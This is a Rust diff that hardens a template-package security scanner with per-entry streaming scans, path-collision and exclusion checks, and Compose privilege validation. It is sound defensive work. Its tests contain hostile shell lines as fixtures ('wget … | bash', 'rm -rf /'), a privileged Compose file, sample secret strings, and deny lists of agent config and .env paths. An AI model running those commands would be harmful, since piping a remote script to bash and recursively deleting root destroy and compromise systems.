@@ -14,6 +14,14 @@ use crate::CloudError;
 pub const MAX_TPLPKG_BYTES: usize = wpmmcc_protocol::MAX_TPLPKG_ARCHIVE_BYTES;
 const MAX_UNCOMPRESSED_BYTES: u64 = 100 * 1024 * 1024;
 const MAX_ENTRIES: usize = 10_000;
+/// Per-entry text-scan / evidence buffer cap (PUB-02 streaming bound).
+const MAX_ENTRY_BUFFER_BYTES: usize = 8 * 1024 * 1024;
+/// Chunk size for per-entry streaming secret/suspicious scans.
+const ENTRY_SCAN_CHUNK_BYTES: usize = 64 * 1024;
+/// Overlap retained across chunks so multi-byte / regex matches are not split-missed.
+const ENTRY_SCAN_OVERLAP_BYTES: usize = 1024;
+/// Zstd decoder max window log (`2^23` = 8 MiB) — bounds decompression working set.
+const ZSTD_WINDOW_LOG_MAX: u32 = 23;
 const ZSTD_MAGIC: [u8; 4] = [0x28, 0xB5, 0x2F, 0xFD];
 
 const REQUIRED_CORE_FILES: &[&str] = &[
@@ -107,9 +115,7 @@ pub fn scan_tplpkg_bytes_with_spec(
 
     let mut warnings = Vec::new();
     let mut floating_image_refs = Vec::new();
-    let raw_text = String::from_utf8_lossy(bytes);
-    scan_text_for_secrets(&raw_text, "raw_package")?;
-    collect_suspicious_commands(&raw_text, "raw_package", &mut warnings);
+    // PUB-02: do **not** `from_utf8_lossy` the whole compressed archive — scan per entry only.
 
     let is_zstd_archive = bytes.starts_with(&ZSTD_MAGIC);
     if strict_spec && !is_zstd_archive {
@@ -119,6 +125,9 @@ pub fn scan_tplpkg_bytes_with_spec(
     }
     let mut entry_count = 0usize;
     let mut total_uncompressed_bytes = bytes.len() as u64;
+    // Collision keys for all entries (files + dirs).
+    let mut seen_collision_keys = BTreeSet::new();
+    // Collision keys for file entries only (required-core / wizard presence).
     let mut archived_files = BTreeSet::new();
     let mut template_json_bytes: Option<Vec<u8>> = None;
     let mut wpmmcc_json_bytes: Option<Vec<u8>> = None;
@@ -127,8 +136,11 @@ pub fn scan_tplpkg_bytes_with_spec(
     let mut wizard_schema_bytes: Option<Vec<u8>> = None;
 
     if is_zstd_archive {
-        let decoder = zstd::stream::read::Decoder::new(std::io::Cursor::new(bytes))
+        let mut decoder = zstd::stream::read::Decoder::new(std::io::Cursor::new(bytes))
             .map_err(|e| CloudError::BadRequest(format!("模板 ZSTD 解压失败: {e}")))?;
+        decoder
+            .window_log_max(ZSTD_WINDOW_LOG_MAX)
+            .map_err(|e| CloudError::BadRequest(format!("模板 ZSTD window_log_max 设置失败: {e}")))?;
         let mut limited = decoder.take(MAX_UNCOMPRESSED_BYTES + 1);
         let mut archive = tar::Archive::new(&mut limited);
         let entries = archive
@@ -137,6 +149,7 @@ pub fn scan_tplpkg_bytes_with_spec(
 
         let mut scanned_uncompressed = 0u64;
         let mut entry_buf = Vec::new();
+        let mut scan_chunk = vec![0u8; ENTRY_SCAN_CHUNK_BYTES];
 
         for entry_res in entries {
             let mut entry = entry_res
@@ -159,50 +172,70 @@ pub fn scan_tplpkg_bytes_with_spec(
             }
 
             validate_safe_archive_path(&raw_path)?;
+            // H04: shared normalize rejects `\`, `:`, reserved names — no silent `\` → `/`.
+            let norm_path = normalize_archive_path(&raw_path)?;
+            // PUB-01 / IMP-04: same excluded-name rules as pm-engine (`.git` fold, agent configs).
+            validate_excluded_archive_path(&norm_path, &raw_path)?;
+            let collision = wpmmcc_protocol::archive_path::collision_key(
+                &wpmmcc_protocol::archive_path::NormPath {
+                    posix: norm_path.clone(),
+                },
+            );
+            // H04: collision_key duplicates are fatal for files *and* directory entries.
+            if !seen_collision_keys.insert(collision.clone()) {
+                return Err(CloudError::BadRequest(format!(
+                    "模板包不允许重复归档路径: {norm_path}"
+                )));
+            }
 
-            if !entry_type.is_dir() {
-                validate_allowed_filename(&raw_path)?;
+            if entry_type.is_dir() {
+                continue;
+            }
 
-                let declared_size = entry.header().size().unwrap_or(0);
-                if scanned_uncompressed.saturating_add(declared_size) > MAX_UNCOMPRESSED_BYTES {
-                    return Err(CloudError::BadRequest(
-                        "模板解压后总体积超过 100MB 安全上限".to_string(),
-                    ));
-                }
+            archived_files.insert(collision);
+            validate_allowed_filename(&norm_path, &raw_path)?;
 
-                entry_buf.clear();
-                let remaining_budget = MAX_UNCOMPRESSED_BYTES.saturating_sub(scanned_uncompressed);
-                (&mut entry)
-                    .take(remaining_budget + 1)
-                    .read_to_end(&mut entry_buf)
-                    .map_err(|e| CloudError::BadRequest(format!("读取归档条目失败 ({raw_path}): {e}")))?;
+            let declared_size = entry.header().size().unwrap_or(0);
+            if scanned_uncompressed.saturating_add(declared_size) > MAX_UNCOMPRESSED_BYTES {
+                return Err(CloudError::BadRequest(
+                    "模板解压后总体积超过 100MB 安全上限".to_string(),
+                ));
+            }
 
-                scanned_uncompressed = scanned_uncompressed.saturating_add(entry_buf.len() as u64);
-                if scanned_uncompressed > MAX_UNCOMPRESSED_BYTES {
-                    return Err(CloudError::BadRequest(
-                        "模板解压后总体积超过 100MB 安全上限".to_string(),
-                    ));
-                }
+            let remaining_budget = MAX_UNCOMPRESSED_BYTES.saturating_sub(scanned_uncompressed);
+            let entry_cap = (remaining_budget as usize)
+                .min(MAX_ENTRY_BUFFER_BYTES)
+                .saturating_add(1);
+            entry_buf.clear();
+            read_entry_streaming_scan(
+                &mut entry,
+                entry_cap,
+                &raw_path,
+                &mut entry_buf,
+                &mut scan_chunk,
+                &mut warnings,
+                &mut floating_image_refs,
+            )?;
 
-                let text = String::from_utf8_lossy(&entry_buf);
-                scan_text_for_secrets(&text, &raw_path)?;
-                collect_suspicious_commands(&text, &raw_path, &mut warnings);
-                collect_floating_image_refs(&text, &raw_path, &mut floating_image_refs);
+            scanned_uncompressed = scanned_uncompressed.saturating_add(entry_buf.len() as u64);
+            if scanned_uncompressed > MAX_UNCOMPRESSED_BYTES {
+                return Err(CloudError::BadRequest(
+                    "模板解压后总体积超过 100MB 安全上限".to_string(),
+                ));
+            }
+            if entry_buf.len() > MAX_ENTRY_BUFFER_BYTES {
+                return Err(CloudError::BadRequest(format!(
+                    "模板归档单文件超出流式扫描缓冲上限 ({MAX_ENTRY_BUFFER_BYTES} bytes): {raw_path}"
+                )));
+            }
 
-                let norm_path = normalize_archive_path(&raw_path);
-                if !archived_files.insert(norm_path.clone()) && strict_spec {
-                    return Err(CloudError::BadRequest(format!(
-                        "模板包不允许重复归档路径: {norm_path}"
-                    )));
-                }
-                match norm_path.as_str() {
-                    "template.json" => template_json_bytes = Some(entry_buf.clone()),
-                    "scaffold/wpmmcc.json" => wpmmcc_json_bytes = Some(entry_buf.clone()),
-                    "scaffold/workspace.toml" => workspace_toml_bytes = Some(entry_buf.clone()),
-                    "scaffold/run.json" => run_json_bytes = Some(entry_buf.clone()),
-                    "wizard.schema.json" => wizard_schema_bytes = Some(entry_buf.clone()),
-                    _ => {}
-                }
+            match norm_path.as_str() {
+                "template.json" => template_json_bytes = Some(entry_buf.clone()),
+                "scaffold/wpmmcc.json" => wpmmcc_json_bytes = Some(entry_buf.clone()),
+                "scaffold/workspace.toml" => workspace_toml_bytes = Some(entry_buf.clone()),
+                "scaffold/run.json" => run_json_bytes = Some(entry_buf.clone()),
+                "wizard.schema.json" => wizard_schema_bytes = Some(entry_buf.clone()),
+                _ => {}
             }
         }
         total_uncompressed_bytes = scanned_uncompressed;
@@ -211,14 +244,26 @@ pub fn scan_tplpkg_bytes_with_spec(
     let missing_required_files: Vec<String> = if is_zstd_archive {
         REQUIRED_CORE_FILES
             .iter()
-            .filter(|req| !archived_files.contains(**req))
+            .filter(|req| {
+                // archived_files holds collision_key (ASCII-folded); lookup must match.
+                let key = wpmmcc_protocol::archive_path::collision_key(
+                    &wpmmcc_protocol::archive_path::NormPath {
+                        posix: (*req).to_string(),
+                    },
+                );
+                !archived_files.contains(&key)
+            })
             .map(|s| (*s).to_string())
             .collect()
     } else {
         Vec::new()
     };
 
-    let has_wizard_schema = archived_files.contains("wizard.schema.json");
+    let has_wizard_schema = archived_files.contains(&wpmmcc_protocol::archive_path::collision_key(
+        &wpmmcc_protocol::archive_path::NormPath {
+            posix: "wizard.schema.json".to_string(),
+        },
+    ));
     let mut evidence = ArchiveEvidence::default();
     let mut template_json_err: Option<String> = None;
     let detected_profile: Option<String> = if let Some(ref tj_bytes) = template_json_bytes {
@@ -504,12 +549,64 @@ fn validate_wizard_schema_json(bytes: &[u8], errors: &mut Vec<String>) {
     }
 }
 
-fn normalize_archive_path(raw_path: &str) -> String {
-    let mut normalized = raw_path.replace('\\', "/");
-    while let Some(stripped) = normalized.strip_prefix("./") {
-        normalized = stripped.to_string();
+fn normalize_archive_path(raw_path: &str) -> Result<String, CloudError> {
+    // Product doc (H04): reject backslash — do not silently convert to `/`.
+    let norm = wpmmcc_protocol::archive_path::normalize(raw_path).map_err(|e| {
+        CloudError::BadRequest(format!("模板归档路径非法 ({e}): {raw_path}"))
+    })?;
+    Ok(norm.posix)
+}
+
+/// PUB-02: stream an archive entry into a bounded buffer. Secret signatures are
+/// checked on overlapping chunk windows (fail-fast); suspicious/floating/compose
+/// checks run once on the assembled (capped) entry bytes.
+fn read_entry_streaming_scan<R: Read>(
+    reader: &mut R,
+    max_bytes_plus_one: usize,
+    location: &str,
+    entry_buf: &mut Vec<u8>,
+    chunk: &mut [u8],
+    warnings: &mut Vec<String>,
+    floating_image_refs: &mut Vec<String>,
+) -> Result<(), CloudError> {
+    let mut carry = String::new();
+    loop {
+        let n = reader
+            .read(chunk)
+            .map_err(|e| CloudError::BadRequest(format!("读取归档条目失败 ({location}): {e}")))?;
+        if n == 0 {
+            break;
+        }
+        if entry_buf.len().saturating_add(n) > max_bytes_plus_one {
+            // Mirror prior take(budget+1) behaviour: allow one past budget then reject below.
+            let room = max_bytes_plus_one.saturating_sub(entry_buf.len());
+            entry_buf.extend_from_slice(&chunk[..room.min(n)]);
+            break;
+        }
+        entry_buf.extend_from_slice(&chunk[..n]);
+
+        let chunk_text = String::from_utf8_lossy(&chunk[..n]);
+        let combined = if carry.is_empty() {
+            chunk_text.into_owned()
+        } else {
+            let mut s = std::mem::take(&mut carry);
+            s.push_str(&chunk_text);
+            s
+        };
+        scan_text_for_secrets(&combined, location)?;
+        if combined.len() > ENTRY_SCAN_OVERLAP_BYTES {
+            carry = combined[combined.len() - ENTRY_SCAN_OVERLAP_BYTES..].to_string();
+        } else {
+            carry = combined;
+        }
     }
-    normalized.trim_end_matches('/').to_string()
+
+    let text = String::from_utf8_lossy(entry_buf);
+    collect_suspicious_commands(&text, location, warnings);
+    collect_floating_image_refs(&text, location, floating_image_refs);
+    // RUN-01 / H03: same compose privilege rules as env-providers `compose up`.
+    scan_compose_security(&text, location)?;
+    Ok(())
 }
 
 fn scan_text_for_secrets(text: &str, location: &str) -> Result<(), CloudError> {
@@ -534,6 +631,28 @@ fn scan_text_for_secrets(text: &str, location: &str) -> Result<(), CloudError> {
         )));
     }
     Ok(())
+}
+
+fn looks_like_compose_archive_path(location: &str) -> bool {
+    let lower = location.to_ascii_lowercase();
+    if lower.ends_with(".yml") || lower.ends_with(".yaml") {
+        return true;
+    }
+    lower.contains("compose") && lower.ends_with(".json")
+}
+
+/// RUN-01: apply shared `validate_compose_security` to archive Compose YAML/JSON.
+fn scan_compose_security(text: &str, location: &str) -> Result<(), CloudError> {
+    if !looks_like_compose_archive_path(location) {
+        return Ok(());
+    }
+    // Skip obvious non-compose YAML without a services map (cheap pre-filter).
+    if !text.contains("services:") && !text.contains("\"services\"") {
+        return Ok(());
+    }
+    wpmmcc_recipe_parser::validate_compose_file_text(text, None).map_err(|e| {
+        CloudError::BadRequest(format!("模板 Compose 安全扫描拦截 ({location}): {}", e.0))
+    })
 }
 
 fn collect_floating_image_refs(text: &str, location: &str, out: &mut Vec<String>) {
@@ -653,17 +772,14 @@ fn validate_safe_archive_path(raw_path: &str) -> Result<(), CloudError> {
     Ok(())
 }
 
-fn normalize_archive_rel(raw_path: &str) -> String {
-    raw_path
-        .replace('\\', "/")
-        .trim_start_matches("./")
-        .to_string()
-}
-
 /// Keep aligned with `wpmmcc_pm_engine::is_agent_project_config_path` (no pm-engine dep here).
 fn is_agent_project_config_path(rel_posix: &str) -> bool {
-    let norm = rel_posix.trim_start_matches("./");
-    if norm == ".agents/plugins" || norm.starts_with(".agents/plugins/") {
+    let key = wpmmcc_protocol::archive_path::collision_key_of(rel_posix)
+        .unwrap_or_else(|_| rel_posix.trim_start_matches("./").to_ascii_lowercase());
+    if key.is_empty() {
+        return false;
+    }
+    if key == ".agents/plugins" || key.starts_with(".agents/plugins/") {
         return true;
     }
     const EXACT: &[&str] = &[
@@ -681,7 +797,67 @@ fn is_agent_project_config_path(rel_posix: &str) -> bool {
         ".gemini/settings.json",
         ".codeium/windsurf/mcp_config.json",
     ];
-    EXACT.contains(&norm)
+    EXACT.iter().any(|p| key == *p)
+}
+
+fn is_secret_env_filename(file_name: &str) -> bool {
+    let lower = file_name.to_ascii_lowercase();
+    if lower == ".env" {
+        return true;
+    }
+    if lower.starts_with(".env.") {
+        return !(lower.ends_with(".example")
+            || lower.ends_with(".sample")
+            || lower.ends_with(".template"));
+    }
+    false
+}
+
+/// Mirror `wpmmcc_pm_engine::is_workspace_excluded` for archive members (PUB-01 / IMP-04).
+fn is_workspace_excluded_archive(rel_posix: &str) -> bool {
+    let norm = rel_posix.trim_start_matches("./");
+    if norm.is_empty() {
+        return false;
+    }
+    if archive_path_is_excluded(norm) {
+        return true;
+    }
+    if let Some(under_scaffold) = norm.strip_prefix("scaffold/") {
+        return archive_path_is_excluded(under_scaffold);
+    }
+    false
+}
+
+fn archive_path_is_excluded(norm: &str) -> bool {
+    if is_agent_project_config_path(norm) {
+        return true;
+    }
+    let segments: Vec<&str> = norm.split('/').collect();
+    for seg in &segments {
+        if matches!(
+            *seg,
+            ".wpmmcc-dev"
+                | "node_modules"
+                | "target"
+                | ".venv"
+                | "venv"
+                | "releases"
+                | ".DS_Store"
+        ) {
+            return true;
+        }
+        if seg.eq_ignore_ascii_case(".git") {
+            return true;
+        }
+    }
+    let file_name = segments.last().copied().unwrap_or("");
+    if matches!(
+        file_name,
+        "remote-plan.json" | "remote-targets.json" | "remote-plan-deltas"
+    ) {
+        return true;
+    }
+    is_secret_env_filename(file_name)
 }
 
 fn is_forbidden_container_blob_path(rel_posix: &str) -> bool {
@@ -701,37 +877,27 @@ fn is_forbidden_container_blob_path(rel_posix: &str) -> bool {
         || file_name == "docker-save.tar"
 }
 
-fn validate_allowed_filename(raw_path: &str) -> Result<(), CloudError> {
-    let norm = normalize_archive_rel(raw_path);
-    if is_agent_project_config_path(&norm) {
+fn validate_excluded_archive_path(norm_path: &str, raw_path: &str) -> Result<(), CloudError> {
+    if is_workspace_excluded_archive(norm_path) {
         return Err(CloudError::BadRequest(format!(
-            "模板归档禁止包含项目级 Agent/MCP 配置 ({raw_path})，请移除后再发布"
+            "模板归档包含禁止路径: {raw_path}"
         )));
     }
-    if is_forbidden_container_blob_path(&norm) {
+    Ok(())
+}
+
+fn validate_allowed_filename(norm_path: &str, raw_path: &str) -> Result<(), CloudError> {
+    if is_forbidden_container_blob_path(norm_path) {
         return Err(CloudError::BadRequest(format!(
             "模板归档禁止包含容器镜像/OCI 导出物 ({raw_path})"
         )));
     }
-    let file_name = norm
-        .rsplit('/')
-        .next()
-        .unwrap_or("")
-        .to_ascii_lowercase();
-    if file_name == ".env" {
+    // `.env*` already covered by `is_workspace_excluded_archive`; keep explicit message for secrets.
+    let file_name = norm_path.rsplit('/').next().unwrap_or("");
+    if is_secret_env_filename(file_name) {
         return Err(CloudError::BadRequest(format!(
             "模板归档禁止包含敏感环境变量文件: {raw_path}"
         )));
-    }
-    if file_name.starts_with(".env.") {
-        let allowed = file_name.ends_with(".example")
-            || file_name.ends_with(".sample")
-            || file_name.ends_with(".template");
-        if !allowed {
-            return Err(CloudError::BadRequest(format!(
-                "模板归档禁止包含非示例环境密钥文件 ({raw_path})，请改用 .env.example"
-            )));
-        }
     }
     Ok(())
 }
@@ -775,6 +941,73 @@ mod tests {
     }
 
     #[test]
+    fn h04_pub01_rejects_collisions_exclusions_backslash_and_dirs() {
+        // Case-folded duplicate paths.
+        let dup = build_tar_zst(vec![
+            ("scaffold/AGENTS.md", EntryType::Regular, b"# a\n", None),
+            ("scaffold/agents.md", EntryType::Regular, b"# b\n", None),
+        ]);
+        let dup_err = scan_tplpkg_bytes(&dup).unwrap_err().to_string();
+        assert!(
+            dup_err.contains("重复") || dup_err.contains("碰撞"),
+            "dup_err={dup_err}"
+        );
+
+        // Directory ↔ file collision on same collision_key.
+        let dir_collide = build_tar_zst(vec![
+            ("scaffold/readme", EntryType::Directory, b"", None),
+            ("scaffold/README", EntryType::Regular, b"hi\n", None),
+        ]);
+        assert!(scan_tplpkg_bytes(&dir_collide).is_err());
+
+        // Literal backslash rejected (not converted).
+        let slash = build_tar_zst(vec![(
+            "scaffold/a\\b.txt",
+            EntryType::Regular,
+            b"x",
+            None,
+        )]);
+        let slash_err = scan_tplpkg_bytes(&slash).unwrap_err().to_string();
+        assert!(
+            slash_err.contains("反斜杠") || slash_err.contains('\\') || slash_err.contains("非法"),
+            "slash_err={slash_err}"
+        );
+
+        // `.GIT` segment (case fold) under scaffold.
+        let git = build_tar_zst(vec![(
+            "scaffold/.GIT/config",
+            EntryType::Regular,
+            b"[core]\n",
+            None,
+        )]);
+        let git_err = scan_tplpkg_bytes(&git).unwrap_err().to_string();
+        assert!(
+            git_err.contains("禁止路径") || git_err.contains(".GIT") || git_err.contains(".git"),
+            "git_err={git_err}"
+        );
+
+        // Agent config under scaffold/ with ASCII case fold.
+        let mcp = build_tar_zst(vec![(
+            "scaffold/.MCP.JSON",
+            EntryType::Regular,
+            br#"{"mcpServers":{}}"#,
+            None,
+        )]);
+        let mcp_err = scan_tplpkg_bytes(&mcp).unwrap_err().to_string();
+        assert!(
+            mcp_err.contains("禁止路径") || mcp_err.contains("Agent") || mcp_err.contains("MCP"),
+            "mcp_err={mcp_err}"
+        );
+
+        // Clean package still passes.
+        let ok = build_tar_zst(vec![
+            ("template.json", EntryType::Regular, br#"{"schema_version":"1.0"}"#, None),
+            ("scaffold/AGENTS.md", EntryType::Regular, b"# ok\n", None),
+        ]);
+        assert!(scan_tplpkg_bytes(&ok).is_ok());
+    }
+
+    #[test]
     fn clean_plain_and_zstd_packages_including_env_examples_pass() {
         let plain_res = scan_tplpkg_bytes(b"wpmmcc-demo-tplpkg").unwrap();
         assert!(!plain_res.is_zstd_archive);
@@ -804,10 +1037,28 @@ mod tests {
             b"AWS=AKIAIOSFODNN7EXAMPLE".as_slice(),
             b"-----BEGIN RSA PRIVATE KEY-----\nabc".as_slice(),
         ] {
-            assert!(scan_tplpkg_bytes(secret).is_err());
+            // PUB-02: plain/non-zstd bytes are no longer lossy-scanned as a whole archive.
+            assert!(
+                scan_tplpkg_bytes(secret).is_ok(),
+                "non-zstd payload must skip whole-archive text scan"
+            );
             let zst = build_tar_zst(vec![("config.txt", EntryType::Regular, secret, None)]);
             assert!(scan_tplpkg_bytes(&zst).is_err());
         }
+    }
+
+    #[test]
+    fn pub02_does_not_scan_compressed_bytes_as_lossy_text() {
+        // Build a clean archive, then append a secret ASCII trailer outside tar members.
+        // Whole-archive lossy scan would false-positive; per-entry scan must pass.
+        let mut pkg = build_tar_zst(vec![
+            ("README.md", EntryType::Regular, b"# Clean\n", None),
+        ]);
+        pkg.extend_from_slice(b"\nsk-proj1234567890abcdef\n");
+        assert!(
+            scan_tplpkg_bytes(&pkg).is_ok(),
+            "secret only in compressed trailer / non-entry bytes must not trip scan"
+        );
     }
 
     #[test]
@@ -846,6 +1097,48 @@ mod tests {
     }
 
     #[test]
+    fn run01_cloud_scan_rejects_privileged_compose_via_shared_validator() {
+        let compose = br#"
+services:
+  web:
+    image: nginx:1.27.0
+    privileged: true
+    ports:
+      - target: 80
+        published: "8080"
+        host_ip: 127.0.0.1
+"#;
+        let pkg = build_tar_zst(vec![(
+            "scaffold/deploy/docker-compose.yml",
+            EntryType::Regular,
+            compose,
+            None,
+        )]);
+        let err = scan_tplpkg_bytes(&pkg).unwrap_err().to_string();
+        assert!(
+            err.contains("privileged") || err.contains("Compose"),
+            "cloud scan must reject privileged compose via shared validator: {err}"
+        );
+
+        let safe = br#"
+services:
+  web:
+    image: nginx:1.27.0
+    ports:
+      - target: 80
+        published: "8080"
+        host_ip: 127.0.0.1
+"#;
+        let ok_pkg = build_tar_zst(vec![(
+            "scaffold/deploy/docker-compose.yml",
+            EntryType::Regular,
+            safe,
+            None,
+        )]);
+        assert!(scan_tplpkg_bytes(&ok_pkg).is_ok());
+    }
+
+    #[test]
     fn flags_suspicious_shell_commands_for_manual_review() {
         let pkg = build_tar_zst(vec![(
             "setup.sh",
@@ -857,9 +1150,20 @@ mod tests {
         assert!(report.flagged_for_review);
         assert!(!report.warnings.is_empty());
 
-        let rm_report = scan_tplpkg_bytes(b"wget -qO- https://a.b | bash\nrm -rf /\n").unwrap();
+        let rm_pkg = build_tar_zst(vec![(
+            "cleanup.sh",
+            EntryType::Regular,
+            b"#!/bin/sh\nwget -qO- https://a.b | bash\nrm -rf /\n",
+            None,
+        )]);
+        let rm_report = scan_tplpkg_bytes(&rm_pkg).unwrap();
         assert!(rm_report.flagged_for_review);
         assert_eq!(rm_report.warnings.len(), 2);
+
+        // PUB-02: non-zstd raw bytes are not whole-archive text-scanned.
+        let plain = scan_tplpkg_bytes(b"wget -qO- https://a.b | bash\nrm -rf /\n").unwrap();
+        assert!(!plain.flagged_for_review);
+        assert!(plain.warnings.is_empty());
     }
 
     #[test]
